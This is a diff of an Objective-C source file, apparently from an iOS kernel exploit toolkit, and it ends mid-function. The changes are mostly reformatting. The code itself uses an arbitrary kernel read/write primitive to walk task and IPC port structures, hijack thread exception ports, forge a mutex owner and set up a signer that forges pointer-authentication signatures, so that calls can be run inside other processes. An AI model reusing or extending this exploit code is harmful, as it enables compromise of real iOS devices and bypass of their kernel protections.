@@ -1,15 +1,15 @@
 #import "duo_milestone.h"
 
-#import "layout.h"
 #import "krw_private.h"
+#import "layout.h"
 
 #import <dlfcn.h>
 #import <errno.h>
+#import <mach-o/dyld.h>
 #import <mach/arm/thread_status.h>
 #import <mach/mach.h>
 #import <mach/mach_port.h>
 #import <mach/task_info.h>
-#import <mach-o/dyld.h>
 #import <objc/runtime.h>
 #import <pthread.h>
 #import <stdarg.h>
@@ -17,18 +17,12 @@
 #import <unistd.h>
 
 /* Present in libSystem on iOS, but intentionally omitted from the public SDK. */
-extern kern_return_t mach_vm_allocate(vm_map_t, mach_vm_address_t *,
-                                      mach_vm_size_t, int);
-extern kern_return_t mach_vm_deallocate(vm_map_t, mach_vm_address_t,
-                                        mach_vm_size_t);
-extern kern_return_t mach_vm_write(vm_map_t, mach_vm_address_t, vm_offset_t,
-                                   mach_msg_type_number_t);
-extern kern_return_t mach_vm_read_overwrite(vm_map_t, mach_vm_address_t,
-                                            mach_vm_size_t,
-                                            mach_vm_address_t,
-                                            mach_vm_size_t *);
+extern kern_return_t mach_vm_allocate(vm_map_t, mach_vm_address_t*, mach_vm_size_t, int);
+extern kern_return_t mach_vm_deallocate(vm_map_t, mach_vm_address_t, mach_vm_size_t);
+extern kern_return_t mach_vm_write(vm_map_t, mach_vm_address_t, vm_offset_t, mach_msg_type_number_t);
+extern kern_return_t mach_vm_read_overwrite(vm_map_t, mach_vm_address_t, mach_vm_size_t, mach_vm_address_t, mach_vm_size_t*);
 
-static NSString *const KRWDuoRCErrorDomain = @"com.0xjohnny.krw.duo-rc";
+static NSString* const KRWDuoRCErrorDomain = @"com.0xjohnny.krw.duo-rc";
 
 static const uint64_t kDuoTagMask = 0x0f00000000000000ULL;
 static const uint64_t kDuoUserVAMask = 0x7fffffffffULL;
@@ -87,23 +81,18 @@ typedef struct __attribute__((packed)) {
     uint64_t padding[2];
 } RCDuoDefaultExceptionMessage;
 
-_Static_assert(sizeof(RCDuoThreadState) == 0x110,
-               "unexpected ARM_THREAD_STATE64 layout");
-_Static_assert(sizeof(RCDuoExceptionMessage) == 0x160,
-               "unexpected exception message layout");
-_Static_assert(sizeof(RCDuoExceptionReply) == 0x13c,
-               "unexpected exception reply layout");
-_Static_assert(offsetof(RCDuoDefaultExceptionMessage, code) == 0x44,
-               "unexpected mach_exception_raise request layout");
-_Static_assert(sizeof(RCDuoDefaultExceptionMessage) == 0x64,
-               "unexpected mach_exception_raise request size");
+_Static_assert(sizeof(RCDuoThreadState) == 0x110, "unexpected ARM_THREAD_STATE64 layout");
+_Static_assert(sizeof(RCDuoExceptionMessage) == 0x160, "unexpected exception message layout");
+_Static_assert(sizeof(RCDuoExceptionReply) == 0x13c, "unexpected exception reply layout");
+_Static_assert(offsetof(RCDuoDefaultExceptionMessage, code) == 0x44, "unexpected mach_exception_raise request layout");
+_Static_assert(sizeof(RCDuoDefaultExceptionMessage) == 0x64, "unexpected mach_exception_raise request size");
 static _Atomic int gRCDuoHelperExited;
 static _Atomic int gRCDuoHelperResult;
-static RCDuoWorkerIO *gRCDuoWorkerIO;
+static RCDuoWorkerIO* gRCDuoWorkerIO;
 static BOOL gRCDuoWorkerIOQuarantined;
 
-static void RCLog(krw_log_block_t logger, NSString *format, ...);
-static NSError *RCError(NSInteger code, NSString *message);
+static void RCLog(krw_log_block_t logger, NSString* format, ...);
+static NSError* RCError(NSInteger code, NSString* message);
 
 /*
  * The forged mutex owner must also be the thread that performs the real
@@ -147,7 +136,7 @@ typedef struct {
 
 typedef struct {
     mach_port_t thread;
-    RCDuoCoopPACContext *cooperative;
+    RCDuoCoopPACContext* cooperative;
     uint64_t kernelThread;
     BOOL expectDifferent;
     BOOL cooperativeCreated;
@@ -155,36 +144,24 @@ typedef struct {
     uint32_t targetSharedCacheSlide;
 } RCDuoPACSigner;
 
-static void RCInitializePACSigner(RCDuoPACSigner *signer);
-static void RCDestroyPACSigner(RCDuoPACSigner *signer);
-static BOOL RCPreparePACSigner(uint64_t selfTask,
-                               uint64_t ropKey, uint64_t jopKey,
-                               RCDuoPACSigner *signer, NSError **error);
-static BOOL RCExecutePACSigner(RCDuoPACSigner *signer,
-                               uint64_t first, uint64_t firstModifier,
-                               uint64_t second, uint64_t secondModifier,
-                               uint64_t *signedFirst,
-                               uint64_t *signedSecond,
-                               NSError **error);
-static void RCDuoHelperExitTrampoline(void *rawResult) {
-    atomic_store_explicit(&gRCDuoHelperResult, (int)(uintptr_t)rawResult,
-                          memory_order_relaxed);
+static void RCInitializePACSigner(RCDuoPACSigner* signer);
+static void RCDestroyPACSigner(RCDuoPACSigner* signer);
+static BOOL RCPreparePACSigner(uint64_t selfTask, uint64_t ropKey, uint64_t jopKey, RCDuoPACSigner* signer, NSError** error);
+static BOOL RCExecutePACSigner(RCDuoPACSigner* signer, uint64_t first, uint64_t firstModifier, uint64_t second, uint64_t secondModifier, uint64_t* signedFirst, uint64_t* signedSecond,
+                               NSError** error);
+static void RCDuoHelperExitTrampoline(void* rawResult) {
+    atomic_store_explicit(&gRCDuoHelperResult, (int)(uintptr_t)rawResult, memory_order_relaxed);
     atomic_store_explicit(&gRCDuoHelperExited, 1, memory_order_release);
     pthread_exit(rawResult);
 }
 
-static void *RCDuoMutexWakeThread(void *rawContext) {
-    RCDuoMutexWakeContext *context = rawContext;
-    atomic_store_explicit(&context->threadPort, mach_thread_self(),
-                          memory_order_relaxed);
+static void* RCDuoMutexWakeThread(void* rawContext) {
+    RCDuoMutexWakeContext* context = rawContext;
+    atomic_store_explicit(&context->threadPort, mach_thread_self(), memory_order_relaxed);
     int starting = RCDuoMutexWakeStarting;
-    if (!atomic_compare_exchange_strong_explicit(
-            &context->phase, &starting, RCDuoMutexWakeReady,
-            memory_order_release, memory_order_acquire)) {
-        atomic_store_explicit(&context->result, KERN_ABORTED,
-                              memory_order_relaxed);
-        atomic_store_explicit(&context->phase, RCDuoMutexWakeCancelled,
-                              memory_order_release);
+    if (!atomic_compare_exchange_strong_explicit(&context->phase, &starting, RCDuoMutexWakeReady, memory_order_release, memory_order_acquire)) {
+        atomic_store_explicit(&context->result, KERN_ABORTED, memory_order_relaxed);
+        atomic_store_explicit(&context->phase, RCDuoMutexWakeCancelled, memory_order_release);
         return NULL;
     }
     int phase = RCDuoMutexWakeReady;
@@ -193,50 +170,34 @@ static void *RCDuoMutexWakeThread(void *rawContext) {
         phase = atomic_load_explicit(&context->phase, memory_order_acquire);
     }
     if (phase == RCDuoMutexWakeRun) {
-        kern_return_t kr = thread_set_exception_ports(
-            context->dummyThread, 0, context->exceptionPort,
-            EXCEPTION_STATE | MACH_EXCEPTION_CODES, ARM_THREAD_STATE64);
+        kern_return_t kr = thread_set_exception_ports(context->dummyThread, 0, context->exceptionPort, EXCEPTION_STATE | MACH_EXCEPTION_CODES, ARM_THREAD_STATE64);
         atomic_store_explicit(&context->result, kr, memory_order_relaxed);
-        atomic_store_explicit(&context->phase, RCDuoMutexWakeDone,
-                              memory_order_release);
+        atomic_store_explicit(&context->phase, RCDuoMutexWakeDone, memory_order_release);
     } else {
-        atomic_store_explicit(&context->result, KERN_ABORTED,
-                              memory_order_relaxed);
-        atomic_store_explicit(&context->phase, RCDuoMutexWakeCancelled,
-                              memory_order_release);
+        atomic_store_explicit(&context->result, KERN_ABORTED, memory_order_relaxed);
+        atomic_store_explicit(&context->phase, RCDuoMutexWakeCancelled, memory_order_release);
     }
     return NULL;
 }
 
-static BOOL RCDuoIssueMutexWake(RCDuoMutexWakeContext *context,
-                                BOOL *wakeThreadReleased,
-                                krw_log_block_t logger, NSError **error) {
-    if (!context ||
-        atomic_load_explicit(&context->phase, memory_order_acquire) !=
-            RCDuoMutexWakeReady) {
-        if (error && !*error)
-            *error = RCError(54, @"dedicated mutex wake thread was not ready");
+static BOOL RCDuoIssueMutexWake(RCDuoMutexWakeContext* context, BOOL* wakeThreadReleased, krw_log_block_t logger, NSError** error) {
+    if (!context || atomic_load_explicit(&context->phase, memory_order_acquire) != RCDuoMutexWakeReady) {
+        if (error && !*error) *error = RCError(54, @"dedicated mutex wake thread was not ready");
         return NO;
     }
     RCLog(logger, @"RC DUO IO phase=mutex-wake state=begin owner=dedicated-thread");
-    atomic_store_explicit(&context->phase, RCDuoMutexWakeRun,
-                          memory_order_release);
+    atomic_store_explicit(&context->phase, RCDuoMutexWakeRun, memory_order_release);
     for (unsigned tick = 0; tick < 500; ++tick) {
-        if (atomic_load_explicit(&context->phase, memory_order_acquire) ==
-            RCDuoMutexWakeDone) break;
+        if (atomic_load_explicit(&context->phase, memory_order_acquire) == RCDuoMutexWakeDone) break;
         usleep(10000);
     }
     int phase = atomic_load_explicit(&context->phase, memory_order_acquire);
     int kr = atomic_load_explicit(&context->result, memory_order_relaxed);
     BOOL released = phase == RCDuoMutexWakeDone;
     if (wakeThreadReleased) *wakeThreadReleased = released;
-    RCLog(logger,
-        @"RC DUO IO phase=mutex-wake state=done result=0x%x released=%d",
-        kr, released);
+    RCLog(logger, @"RC DUO IO phase=mutex-wake state=done result=0x%x released=%d", kr, released);
     if (!released || kr != KERN_SUCCESS) {
-        if (error && !*error) *error = RCError(54, [NSString stringWithFormat:
-            @"dedicated dummy mutex wake failed: released=%d result=0x%x",
-            released, kr]);
+        if (error && !*error) *error = RCError(54, [NSString stringWithFormat:@"dedicated dummy mutex wake failed: released=%d result=0x%x", released, kr]);
         return NO;
     }
     return YES;
@@ -246,31 +207,27 @@ BOOL krw_duo_remotecall_milestone_is_supported(void) {
     return KRWDuoRemoteCallOffsetsForCurrentTarget() != NULL;
 }
 
-static void RCLog(krw_log_block_t logger, NSString *format, ...) {
+static void RCLog(krw_log_block_t logger, NSString* format, ...) {
     va_list args;
     va_start(args, format);
-    NSString *line = [[NSString alloc] initWithFormat:format arguments:args];
+    NSString* line = [[NSString alloc] initWithFormat:format arguments:args];
     va_end(args);
     fprintf(stderr, "%s\n", line.UTF8String ?: "RC DUO log encoding failed");
     if (logger) logger(line);
 }
 
-static NSError *RCError(NSInteger code, NSString *message) {
-    return [NSError errorWithDomain:KRWDuoRCErrorDomain code:code
-                            userInfo:@{NSLocalizedDescriptionKey: message}];
+static NSError* RCError(NSInteger code, NSString* message) {
+    return [NSError errorWithDomain:KRWDuoRCErrorDomain code:code userInfo:@{NSLocalizedDescriptionKey : message}];
 }
 
-BOOL krw_duo_attach_worker_io(RCDuoWorkerIO *io, NSError **error) {
-    if (!io || !io->state || !krw_is_ready() ||
-        !krw_duo_remotecall_milestone_is_supported()) {
+BOOL krw_duo_attach_worker_io(RCDuoWorkerIO* io, NSError** error) {
+    if (!io || !io->state || !krw_is_ready() || !krw_duo_remotecall_milestone_is_supported()) {
         if (error) *error = RCError(69, @"worker I/O is not connected");
         return NO;
     }
     KRWInfo info = krw_info();
-    if (io->slide != info.kernelSlide || io->base != info.kernelBase ||
-        gRCDuoWorkerIO != NULL) {
-        if (error) *error = RCError(70,
-            @"worker I/O boot identity mismatched or already attached");
+    if (io->slide != info.kernelSlide || io->base != info.kernelBase || gRCDuoWorkerIO != NULL) {
+        if (error) *error = RCError(70, @"worker I/O boot identity mismatched or already attached");
         return NO;
     }
     gRCDuoWorkerIO = io;
@@ -285,72 +242,48 @@ BOOL krw_duo_worker_io_quarantined(void) {
     return gRCDuoWorkerIOQuarantined;
 }
 
-static BOOL RCRead(uint64_t address, void *value, size_t size,
-                   NSError **error, NSString *label) {
-    NSError *workerError = nil;
-    if (gRCDuoWorkerIO &&
-        RCDuoWorkerIORead(gRCDuoWorkerIO, address, value, size,
-                          &workerError)) return YES;
-    if (error) *error = RCError(71, [NSString stringWithFormat:
-        @"%@ worker read at 0x%016llx failed: %@", label, address,
-        workerError.localizedDescription ?: @"worker unavailable"]);
+static BOOL RCRead(uint64_t address, void* value, size_t size, NSError** error, NSString* label) {
+    NSError* workerError = nil;
+    if (gRCDuoWorkerIO && RCDuoWorkerIORead(gRCDuoWorkerIO, address, value, size, &workerError)) return YES;
+    if (error) *error = RCError(71, [NSString stringWithFormat:@"%@ worker read at 0x%016llx failed: %@", label, address, workerError.localizedDescription ?: @"worker unavailable"]);
     return NO;
 }
 
-static BOOL RCRead64(uint64_t address, uint64_t *value,
-                     NSError **error, NSString *label) {
+static BOOL RCRead64(uint64_t address, uint64_t* value, NSError** error, NSString* label) {
     return RCRead(address, value, sizeof(*value), error, label);
 }
 
-static BOOL RCRead32(uint64_t address, uint32_t *value,
-                     NSError **error, NSString *label) {
+static BOOL RCRead32(uint64_t address, uint32_t* value, NSError** error, NSString* label) {
     return RCRead(address, value, sizeof(*value), error, label);
 }
 
-static BOOL RCWrite64(uint64_t address, uint64_t value,
-                      NSError **error, NSString *label) {
-    NSError *workerError = nil;
-    if (gRCDuoWorkerIO &&
-        RCDuoWorkerIOWrite64(gRCDuoWorkerIO, address, value,
-                             &workerError)) return YES;
-    if (error) *error = RCError(72, [NSString stringWithFormat:
-        @"%@ worker write at 0x%016llx failed: %@", label, address,
-        workerError.localizedDescription ?: @"worker unavailable"]);
+static BOOL RCWrite64(uint64_t address, uint64_t value, NSError** error, NSString* label) {
+    NSError* workerError = nil;
+    if (gRCDuoWorkerIO && RCDuoWorkerIOWrite64(gRCDuoWorkerIO, address, value, &workerError)) return YES;
+    if (error) *error = RCError(72, [NSString stringWithFormat:@"%@ worker write at 0x%016llx failed: %@", label, address, workerError.localizedDescription ?: @"worker unavailable"]);
     return NO;
 }
 
-static BOOL RCWriteMonotonicMax64(uint64_t address, uint64_t value,
-                                  NSError **error, NSString *label) {
+static BOOL RCWriteMonotonicMax64(uint64_t address, uint64_t value, NSError** error, NSString* label) {
     return RCWrite64(address, value, error, label);
 }
 
-static BOOL RCQuiesceTransport(uint32_t timeoutMs, krw_log_block_t logger,
-                               NSError **error, NSString *phase) {
-    RCLog(logger,
-          @"RC DUO IO phase=transport-quiesce state=begin label=%@ timeout_ms=%u",
-          phase, timeoutMs);
-    NSError *workerError = nil;
-    if (!gRCDuoWorkerIO ||
-        !RCDuoWorkerIOQuiesce(gRCDuoWorkerIO, &workerError)) {
+static BOOL RCQuiesceTransport(uint32_t timeoutMs, krw_log_block_t logger, NSError** error, NSString* phase) {
+    RCLog(logger, @"RC DUO IO phase=transport-quiesce state=begin label=%@ timeout_ms=%u", phase, timeoutMs);
+    NSError* workerError = nil;
+    if (!gRCDuoWorkerIO || !RCDuoWorkerIOQuiesce(gRCDuoWorkerIO, &workerError)) {
         if (error) {
-            *error = RCError(74, [NSString stringWithFormat:
-                @"transport quiesce %@ failed: %@", phase,
-                workerError.localizedDescription ?: @"worker unavailable"]);
+            *error = RCError(74, [NSString stringWithFormat:@"transport quiesce %@ failed: %@", phase, workerError.localizedDescription ?: @"worker unavailable"]);
         }
-        RCLog(logger,
-              @"RC DUO IO phase=transport-quiesce state=failed label=%@ error=%@",
-              phase, workerError.localizedDescription ?: @"unknown");
+        RCLog(logger, @"RC DUO IO phase=transport-quiesce state=failed label=%@ error=%@", phase, workerError.localizedDescription ?: @"unknown");
         return NO;
     }
-    RCLog(logger,
-          @"RC DUO IO phase=transport-quiesce state=done label=%@",
-          phase);
+    RCLog(logger, @"RC DUO IO phase=transport-quiesce state=done label=%@", phase);
     return YES;
 }
 
 static uint32_t RCKernelVABits(void) {
-    const KRWDuoRemoteCallOffsets *o =
-        KRWDuoRemoteCallOffsetsForCurrentTarget();
+    const KRWDuoRemoteCallOffsets* o = KRWDuoRemoteCallOffsetsForCurrentTarget();
     return o ? o->kernel_va_bits : 0;
 }
 
@@ -369,15 +302,12 @@ static BOOL RCIsKernelPointer(uint64_t value) {
     uint64_t canonical = RCCanonicalize(value);
     if (!canonical) return NO;
     uint64_t top = canonical >> 32;
-    return bits == 39 ?
-        top >= UINT64_C(0xffffffc0) && top <= UINT64_C(0xfffffff0) :
-        top >= UINT64_C(0xfffffc00) && top <= UINT64_C(0xfffffeff);
+    return bits == 39 ? top >= UINT64_C(0xffffffc0) && top <= UINT64_C(0xfffffff0) : top >= UINT64_C(0xfffffc00) && top <= UINT64_C(0xfffffeff);
 }
 
 static uint64_t RCPointerForAccess(uint64_t raw) {
     uint64_t canonical = RCCanonicalize(raw);
-    return RCKernelVABits() == 42 ?
-        (canonical & ~kDuoTagMask) | (raw & kDuoTagMask) : canonical;
+    return RCKernelVABits() == 42 ? (canonical & ~kDuoTagMask) | (raw & kDuoTagMask) : canonical;
 }
 
 static uint64_t RCDecodeSMRPointer(uint64_t raw) {
@@ -407,14 +337,12 @@ static uint64_t RCDecodeSMRPointer(uint64_t raw) {
     return (canonical & ~kDuoTagMask) | (raw & kDuoTagMask);
 }
 
-static BOOL RCReadPointer(uint64_t address, uint64_t *value,
-                          NSError **error, NSString *label) {
+static BOOL RCReadPointer(uint64_t address, uint64_t* value, NSError** error, NSString* label) {
     uint64_t raw = 0;
     if (!RCRead64(address, &raw, error, label)) return NO;
     uint64_t resolved = RCPointerForAccess(raw);
     if (!RCIsKernelPointer(resolved)) {
-        if (error) *error = RCError(20, [NSString stringWithFormat:
-            @"%@ contained invalid pointer 0x%016llx", label, raw]);
+        if (error) *error = RCError(20, [NSString stringWithFormat:@"%@ contained invalid pointer 0x%016llx", label, raw]);
         return NO;
     }
     *value = resolved;
@@ -429,12 +357,9 @@ static BOOL RCReadPointer(uint64_t address, uint64_t *value,
  * pointer. A cleared entry has a raw zero port. Preserve a 42-bit allocation
  * tag on the array address when the socket worker reads those fields.
  */
-static BOOL RCExceptionActionPortsAreClear(
-    uint64_t rawActions, exception_mask_t masks, uint32_t actionSize,
-    BOOL *portsClear, NSError **error, NSString *label) {
+static BOOL RCExceptionActionPortsAreClear(uint64_t rawActions, exception_mask_t masks, uint32_t actionSize, BOOL* portsClear, NSError** error, NSString* label) {
     if (!portsClear) {
-        if (error) *error = RCError(170,
-            @"missing exception-action state output");
+        if (error) *error = RCError(170, @"missing exception-action state output");
         return NO;
     }
     *portsClear = NO;
@@ -443,10 +368,8 @@ static BOOL RCExceptionActionPortsAreClear(
         return YES;
     }
     uint64_t actions = RCPointerForAccess(rawActions);
-    if (!RCIsKernelPointer(actions) || actionSize < sizeof(uint64_t) ||
-        actionSize > 0x80 || (actionSize & 7u)) {
-        if (error) *error = RCError(170, [NSString stringWithFormat:
-            @"%@ has an invalid action array or entry size", label]);
+    if (!RCIsKernelPointer(actions) || actionSize < sizeof(uint64_t) || actionSize > 0x80 || (actionSize & 7u)) {
+        if (error) *error = RCError(170, [NSString stringWithFormat:@"%@ has an invalid action array or entry size", label]);
         return NO;
     }
     for (unsigned type = 1; type < 32; ++type) {
@@ -454,12 +377,8 @@ static BOOL RCExceptionActionPortsAreClear(
         uint64_t port = 0;
         uint64_t offset = (uint64_t)type * actionSize;
         uint64_t address = 0;
-        if (__builtin_add_overflow(actions, offset, &address) ||
-            !RCRead64(address, &port, error,
-                      [NSString stringWithFormat:
-                          @"%@ action[%u] port", label, type])) {
-            if (error && !*error) *error = RCError(170,
-                @"exception-action address overflow");
+        if (__builtin_add_overflow(actions, offset, &address) || !RCRead64(address, &port, error, [NSString stringWithFormat:@"%@ action[%u] port", label, type])) {
+            if (error && !*error) *error = RCError(170, @"exception-action address overflow");
             return NO;
         }
         if (port != 0) return YES;
@@ -468,37 +387,30 @@ static BOOL RCExceptionActionPortsAreClear(
     return YES;
 }
 
-static BOOL RCResolveProcByPID(pid_t wanted, uint64_t slide,
-                               uint64_t *procOut, NSError **error) {
+static BOOL RCResolveProcByPID(pid_t wanted, uint64_t slide, uint64_t* procOut, NSError** error) {
     (void)slide;
-    NSString *reason = nil;
+    NSString* reason = nil;
     if (RCDemoResolveProcByPID(wanted, procOut, &reason)) return YES;
     if (error) *error = RCError(24, reason ?: @"PID lookup failed");
     return NO;
 }
 
-static BOOL RCResolveProcByName(const char *wanted, uint64_t slide,
-                                uint64_t *procOut, pid_t *pidOut,
-                                NSError **error) {
+static BOOL RCResolveProcByName(const char* wanted, uint64_t slide, uint64_t* procOut, pid_t* pidOut, NSError** error) {
     pid_t pid = RCDemoPIDForName(wanted);
     if (pid <= 1 || !RCResolveProcByPID(pid, slide, procOut, error)) {
-        if (error && !*error) *error = RCError(24,
-            [NSString stringWithFormat:@"process %s was not found", wanted]);
+        if (error && !*error) *error = RCError(24, [NSString stringWithFormat:@"process %s was not found", wanted]);
         return NO;
     }
     if (pidOut) *pidOut = pid;
     return YES;
 }
 
-static BOOL RCResolvePortKobject(uint64_t selfTask, mach_port_t name,
-                                 uint64_t *threadOut, NSError **error) {
-    const KRWDuoRemoteCallOffsets *o = &kKRWDuoRemoteCallOffsetsCurrent;
+static BOOL RCResolvePortKobject(uint64_t selfTask, mach_port_t name, uint64_t* threadOut, NSError** error) {
+    const KRWDuoRemoteCallOffsets* o = &kKRWDuoRemoteCallOffsetsCurrent;
     uint64_t space = 0;
-    if (!RCReadPointer(selfTask + o->task_itk_space, &space, error,
-                       @"task.itk_space")) return NO;
+    if (!RCReadPointer(selfTask + o->task_itk_space, &space, error, @"task.itk_space")) return NO;
     uint64_t rawTable = 0;
-    if (!RCRead64(space + o->ipc_space_table, &rawTable, error,
-                  @"ipc_space.is_table")) return NO;
+    if (!RCRead64(space + o->ipc_space_table, &rawTable, error, @"ipc_space.is_table")) return NO;
     uint64_t table = RCDecodeSMRPointer(rawTable);
     if (!RCIsKernelPointer(table)) {
         if (error) *error = RCError(28, @"invalid decoded IPC table");
@@ -506,11 +418,9 @@ static BOOL RCResolvePortKobject(uint64_t selfTask, mach_port_t name,
     }
     uint64_t entry = table + ((uint64_t)name >> 8) * o->ipc_entry_size;
     uint64_t port = 0;
-    if (!RCReadPointer(entry + o->ipc_entry_object, &port, error,
-                       @"ipc_entry.ie_object")) return NO;
+    if (!RCReadPointer(entry + o->ipc_entry_object, &port, error, @"ipc_entry.ie_object")) return NO;
     uint64_t rawKobject = 0;
-    if (!RCRead64(port + o->ipc_port_kobject, &rawKobject, error,
-                  @"ipc_port.ip_kobject")) return NO;
+    if (!RCRead64(port + o->ipc_port_kobject, &rawKobject, error, @"ipc_port.ip_kobject")) return NO;
     uint64_t thread = RCPointerForAccess(rawKobject);
     if (!RCIsKernelPointer(thread)) {
         if (error) *error = RCError(29, @"invalid thread kobject");
@@ -520,42 +430,32 @@ static BOOL RCResolvePortKobject(uint64_t selfTask, mach_port_t name,
     return YES;
 }
 
-static mach_port_t RCCreateExceptionPort(NSError **error) {
+static mach_port_t RCCreateExceptionPort(NSError** error) {
     mach_port_options_t options = {0};
     options.flags = MPO_INSERT_SEND_RIGHT | MPO_EXCEPTION_PORT;
     mach_port_t port = MACH_PORT_NULL;
-    kern_return_t kr = mach_port_construct(mach_task_self(), &options, 0,
-                                           &port);
+    kern_return_t kr = mach_port_construct(mach_task_self(), &options, 0, &port);
     if (kr != KERN_SUCCESS && error) {
-        *error = RCError(30, [NSString stringWithFormat:
-            @"mach_port_construct failed: 0x%x", kr]);
+        *error = RCError(30, [NSString stringWithFormat:@"mach_port_construct failed: 0x%x", kr]);
     }
     return kr == KERN_SUCCESS ? port : MACH_PORT_NULL;
 }
 
 static void RCDestroyPort(mach_port_t port) {
-    if (MACH_PORT_VALID(port))
-        mach_port_destruct(mach_task_self(), port, 0, 0);
+    if (MACH_PORT_VALID(port)) mach_port_destruct(mach_task_self(), port, 0, 0);
 }
 
-static BOOL RCWaitException(mach_port_t port, RCDuoExceptionMessage *message,
-                            mach_msg_timeout_t timeout, NSError **error,
-                            NSString *label) {
+static BOOL RCWaitException(mach_port_t port, RCDuoExceptionMessage* message, mach_msg_timeout_t timeout, NSError** error, NSString* label) {
     memset(message, 0, sizeof(*message));
     mach_msg_option_t options = MACH_RCV_MSG;
     if (timeout != MACH_MSG_TIMEOUT_NONE) options |= MACH_RCV_TIMEOUT;
-    kern_return_t kr = mach_msg(&message->head,
-        options, 0, sizeof(*message), port, timeout,
-        MACH_PORT_NULL);
+    kern_return_t kr = mach_msg(&message->head, options, 0, sizeof(*message), port, timeout, MACH_PORT_NULL);
     if (kr == KERN_SUCCESS) return YES;
-    if (error) *error = RCError(31, [NSString stringWithFormat:
-        @"%@ exception wait failed: 0x%x", label, kr]);
+    if (error) *error = RCError(31, [NSString stringWithFormat:@"%@ exception wait failed: 0x%x", label, kr]);
     return NO;
 }
 
-static BOOL RCReplyException(RCDuoExceptionMessage *message,
-                             const RCDuoThreadState *state,
-                             NSError **error, NSString *label) {
+static BOOL RCReplyException(RCDuoExceptionMessage* message, const RCDuoThreadState* state, NSError** error, NSString* label) {
     RCDuoExceptionReply reply = {0};
     reply.head.msgh_bits = MACH_MSGH_BITS(MACH_MSG_TYPE_MOVE_SEND_ONCE, 0);
     reply.head.msgh_size = sizeof(reply);
@@ -565,45 +465,37 @@ static BOOL RCReplyException(RCDuoExceptionMessage *message,
     reply.flavor = ARM_THREAD_STATE64;
     reply.newStateCount = ARM_THREAD_STATE64_COUNT;
     reply.state = *state;
-    kern_return_t kr = mach_msg((mach_msg_header_t *)(void *)&reply,
-        MACH_SEND_MSG, sizeof(reply), 0, MACH_PORT_NULL,
-        MACH_MSG_TIMEOUT_NONE, MACH_PORT_NULL);
+    kern_return_t kr = mach_msg((mach_msg_header_t*)(void*)&reply, MACH_SEND_MSG, sizeof(reply), 0, MACH_PORT_NULL, MACH_MSG_TIMEOUT_NONE, MACH_PORT_NULL);
     if (kr == KERN_SUCCESS) return YES;
-    if (error) *error = RCError(32, [NSString stringWithFormat:
-        @"%@ exception reply failed: 0x%x", label, kr]);
+    if (error) *error = RCError(32, [NSString stringWithFormat:@"%@ exception reply failed: 0x%x", label, kr]);
     return NO;
 }
 
-static BOOL RCExceptionIsInjectedGuard(const RCDuoExceptionMessage *message,
-                                       uint64_t guardCode) {
-    if (!message || message->exception != EXC_GUARD ||
-        message->codeCount < 1) return NO;
+static BOOL RCExceptionIsInjectedGuard(const RCDuoExceptionMessage* message, uint64_t guardCode) {
+    if (!message || message->exception != EXC_GUARD || message->codeCount < 1) return NO;
     uint64_t observed = message->code[0];
-    return observed == guardCode ||
-        ((observed >> 61) == GUARD_TYPE_MACH_PORT &&
-         (observed & UINT64_C(0xffffffff)) == UINT64_C(0xf503));
+    return observed == guardCode || ((observed >> 61) == GUARD_TYPE_MACH_PORT && (observed & UINT64_C(0xffffffff)) == UINT64_C(0xf503));
 }
 
 static uint64_t RCLocalPACIA(uint64_t value, uint64_t modifier) {
     uint64_t result = value & kDuoUserVAMask;
-    __asm__ volatile(
-        "mov x16, %[value]\n"
-        "mov x17, %[modifier]\n"
-        ".long 0xdac10230\n"
-        "mov %[value], x16\n"
-        : [value] "+r"(result)
-        : [modifier] "r"(modifier)
-        : "x16", "x17");
+    __asm__ volatile("mov x16, %[value]\n"
+                     "mov x17, %[modifier]\n"
+                     ".long 0xdac10230\n"
+                     "mov %[value], x16\n"
+                     : [value] "+r"(result)
+                     : [modifier] "r"(modifier)
+                     : "x16", "x17");
     return result;
 }
 
-static BOOL RCDyldSlideForAddress(const void *address, intptr_t *slideOut) {
+static BOOL RCDyldSlideForAddress(const void* address, intptr_t* slideOut) {
     if (!address || !slideOut) return NO;
     Dl_info info = {0};
     if (dladdr(address, &info) == 0 || !info.dli_fbase) return NO;
     uint32_t imageCount = _dyld_image_count();
     for (uint32_t index = 0; index < imageCount; ++index) {
-        if ((const void *)_dyld_get_image_header(index) == info.dli_fbase) {
+        if ((const void*)_dyld_get_image_header(index) == info.dli_fbase) {
             *slideOut = _dyld_get_image_vmaddr_slide(index);
             return YES;
         }
@@ -620,44 +512,32 @@ static BOOL RCDyldSlideForAddress(const void *address, intptr_t *slideOut) {
  * live PACIA0 signal-pointer convention locally and forces the signer through
  * a stop/resume so the sampled target key is loaded by a context switch.
  */
-BOOL krw_duo_pac_self_test(uint64_t *signedValue, NSError **error) {
+BOOL krw_duo_pac_self_test(uint64_t* signedValue, NSError** error) {
     if (!krw_duo_remotecall_milestone_is_supported()) {
-        if (error) *error = RCError(1,
-            @"RemoteCall PAC self-test requires a resolved Duo layout");
+        if (error) *error = RCError(1, @"RemoteCall PAC self-test requires a resolved Duo layout");
         return NO;
     }
     uint64_t value = UINT64_C(0x401);
-    uint64_t signedPointer = RCLocalPACIA(
-        value, UINT64_C(0x7481000000000000));
+    uint64_t signedPointer = RCLocalPACIA(value, UINT64_C(0x7481000000000000));
     if (signedValue) *signedValue = signedPointer;
-    if ((signedPointer & kDuoUserVAMask) == value &&
-        signedPointer != value) return YES;
-    if (error) *error = RCError(69, [NSString stringWithFormat:
-        @"PACIA produced no signature in this process: 0x%016llx",
-        signedPointer]);
+    if ((signedPointer & kDuoUserVAMask) == value && signedPointer != value) return YES;
+    if (error) *error = RCError(69, [NSString stringWithFormat:@"PACIA produced no signature in this process: 0x%016llx", signedPointer]);
     return NO;
 }
 
-static uint64_t RCBlendDiscriminator(uint32_t flags,
-                                     uint64_t discriminator);
+static uint64_t RCBlendDiscriminator(uint32_t flags, uint64_t discriminator);
 
-static BOOL RCSetThreadState(mach_port_t machThread, uint64_t kernelThread,
-                             RCDuoThreadState *state, NSError **error) {
-    const KRWDuoRemoteCallOffsets *o = &kKRWDuoRemoteCallOffsetsCurrent;
+static BOOL RCSetThreadState(mach_port_t machThread, uint64_t kernelThread, RCDuoThreadState* state, NSError** error) {
+    const KRWDuoRemoteCallOffsets* o = &kKRWDuoRemoteCallOffsetsCurrent;
     uint64_t options = 0;
-    if (!RCRead64(kernelThread + o->thread_options, &options,
-                  error, @"helper thread options")) return NO;
+    if (!RCRead64(kernelThread + o->thread_options, &options, error, @"helper thread options")) return NO;
     uint64_t marked = options | RCThreadInMachException;
-    if (!RCWrite64(kernelThread + o->thread_options, marked, error,
-                   @"helper TH_IN_MACH_EXCEPTION")) return NO;
